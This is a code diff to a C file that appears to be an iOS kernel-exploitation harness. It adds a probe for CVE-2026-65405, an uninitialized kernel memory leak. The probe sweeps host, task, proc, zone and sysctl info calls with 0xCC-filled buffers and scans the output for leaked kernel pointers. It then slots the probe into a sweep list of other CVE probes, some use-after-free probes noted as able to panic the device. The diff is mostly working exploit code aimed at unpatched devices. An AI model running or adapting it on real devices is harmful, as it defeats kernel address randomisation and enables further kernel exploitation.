@@ -22,6 +22,7 @@
 #include <signal.h>
 #include <sys/mman.h>
 #include <sys/xattr.h>
+#include <libproc.h>
 #include <sys/mount.h>
 #include <setjmp.h>
 #include <stdarg.h>
@@ -2900,6 +2901,120 @@ static void iohid_leak_probe(void)
     log_line("[i] iohid: done svcs=%d keyhits=%d\n", svc_total, key_hits);
 }
 
+// ===== CVE-2026-65405: host/task/proc info uninitialized kernel leak =====
+// STAR Labs: kernel struct fields returned without full init -> kernel
+// pointer residue readable from sandboxed app. Fixed iOS 26.7; almost
+// certainly live on 18.7.8. Probe: pre-fill outputs 0xCC, sweep all
+// flavors of host_statistics64/host_info/task_info/proc_info/
+// mach_zone_info + sysctls, scan residue for kernel pointers.
+static int uninit_hits;
+
+static void uninit_scan(const void *buf, size_t len, const char *tag)
+{
+    const uint8_t *b = buf;
+    for (size_t i = 0; i + 8 <= len; i += 4) {
+        uint64_t q;
+        memcpy(&q, b + i, 8);
+        if ((q & 0xffff000000000000ULL) == 0xffff000000000000ULL
+            && (q & 0xffffffffULL) != 0xccccccccULL) {
+            printf("[i] uninit: KVA %s+0x%zx = 0x%llx\n", tag, i,
+                   (unsigned long long)q);
+            sum_line("uninit: leak %s+0x%zx=0x%llx", tag, i,
+                     (unsigned long long)q);
+            uninit_hits++;
+        }
+    }
+}
+
+static void uninit_leak_probe(void)
+{
+    log_line("[i] uninit: CVE-2026-65405 info-leak sweep start\n");
+    uninit_hits = 0;
+    host_t host = mach_host_self();
+    task_t self = mach_task_self();
+    integer_t buf[2048];
+    char tag[64];
+
+    // host_statistics64 flavors 1..32 (HOST_VM_INFO64 family etc.)
+    for (int fl = 1; fl <= 32; fl++) {
+        memset(buf, 0xCC, sizeof(buf));
+        mach_msg_type_number_t cnt = 2048;
+        kern_return_t kr = host_statistics64(host, (host_flavor_t)fl,
+                                             (host_info64_data_t)buf, &cnt);
+        if (kr == KERN_SUCCESS && cnt > 0) {
+            snprintf(tag, sizeof(tag), "hoststats64.fl%d", fl);
+            uninit_scan(buf, (size_t)cnt * 4, tag);
+        }
+    }
+    // host_info flavors
+    for (int fl = 1; fl <= 16; fl++) {
+        memset(buf, 0xCC, sizeof(buf));
+        mach_msg_type_number_t cnt = 2048;
+        kern_return_t kr = host_info(host, (host_flavor_t)fl,
+                                     (host_info_t)buf, &cnt);
+        if (kr == KERN_SUCCESS && cnt > 0) {
+            snprintf(tag, sizeof(tag), "hostinfo.fl%d", fl);
+            uninit_scan(buf, (size_t)cnt * 4, tag);
+        }
+    }
+    // task_info flavors (TASK_BASIC_INFO_64=5 etc, sweep wide)
+    for (int fl = 1; fl <= 40; fl++) {
+        memset(buf, 0xCC, sizeof(buf));
+        mach_msg_type_number_t cnt = 2048;
+        kern_return_t kr = task_info(self, (task_flavor_t)fl,
+                                     (task_info_t)buf, &cnt);
+        if (kr == KERN_SUCCESS && cnt > 0) {
+            snprintf(tag, sizeof(tag), "taskinfo.fl%d", fl);
+            uninit_scan(buf, (size_t)cnt * 4, tag);
+        }
+    }
+    // proc_info: PROC_INFO_CALL_PIDINFO x flavors on self pid
+    {
+        int pid = getpid();
+        for (int fl = 1; fl <= 40; fl++) {
+            memset(buf, 0xCC, sizeof(buf));
+            int n = proc_info(PROC_INFO_CALL_PIDINFO, pid, fl, 0,
+                              buf, (int)sizeof(buf));
+            if (n > 0) {
+                snprintf(tag, sizeof(tag), "procinfo.fl%d", fl);
+                uninit_scan(buf, (size_t)n, tag);
+            }
+        }
+    }
+    // mach_zone_info flavors
+    for (int fl = 1; fl <= 8; fl++) {
+        memset(buf, 0xCC, sizeof(buf));
+        mach_msg_type_number_t cnt = 2048;
+        kern_return_t kr = mach_zone_info(host, (mach_zone_name_t)fl,
+            (mach_zone_info_t)buf, &cnt);
+        if (kr == KERN_SUCCESS && cnt > 0) {
+            snprintf(tag, sizeof(tag), "zoneinfo.fl%d", fl);
+            uninit_scan(buf, (size_t)cnt * 4, tag);
+        }
+    }
+    // sysctl sweep: kern.* numeric leaves often carry uninit padding
+    {
+        static const char *names[] = {
+            "kern.ipc", "kern.maxvnodes", "kern.maxproc", "kern.argmax",
+            "kern.hostuuid", "kern.uuid", "kern.boottime", "kern.osversion",
+            "kern.osproductversion", "kern.version", "kern.hostname",
+            "net.inet.ip.forwarding", "net.inet6.ip6.forwarding",
+            "hw.machine", "hw.model", "hw.target", "hw.targetvariant",
+            "kern.monotonic", "kern.walltime", NULL
+        };
+        for (int i = 0; names[i]; i++) {
+            memset(buf, 0xCC, sizeof(buf));
+            size_t sz = sizeof(buf);
+            if (sysctlbyname(names[i], buf, &sz, NULL, 0) == 0 && sz > 8) {
+                snprintf(tag, sizeof(tag), "sysctl.%s", names[i]);
+                uninit_scan(buf, sz, tag);
+            }
+        }
+    }
+    sum_line("uninit: sweep done hits=%d", uninit_hits);
+    log_line("[i] uninit: done hits=%d\n", uninit_hits);
+}
+
 // ===== CVE-2026-28992: IOHIDEventServiceFastPathUserClient lifecycle race =====
 // sel2 copyEvent bypasses the per-userclient command gate entirely; sel1
 // close / sel0 open run gated but mutate shared provider client state
@@ -5400,6 +5515,7 @@ static void mediaremoted_probe(void)
         SWEEP_PHASE(cmsg_leak_probe);    // 43654 sbcreatecontrol CMSG padding heap leak
         SWEEP_PHASE(iointerest_leak_probe); // 65371 console-security interest KVA leak
         SWEEP_PHASE(ioprop_leak_probe);    // generic IOKit property KVA sweep (28943-class)
+        SWEEP_PHASE(uninit_leak_probe);    // 65405 host/task/proc info uninit KVA leak
         SWEEP_PHASE(iosf_uaf_probe);     // 112477 IOSurfaceRoot registry UAF - may panic
         SWEEP_PHASE(jpeg_uaf_probe);    // 43816 async+close UAF - BEFORE fuzz wedges queue
         SWEEP_PHASE(jpeg_fuzz43816);    // 43816 field/bufsize/jpegmut/churn fuzz
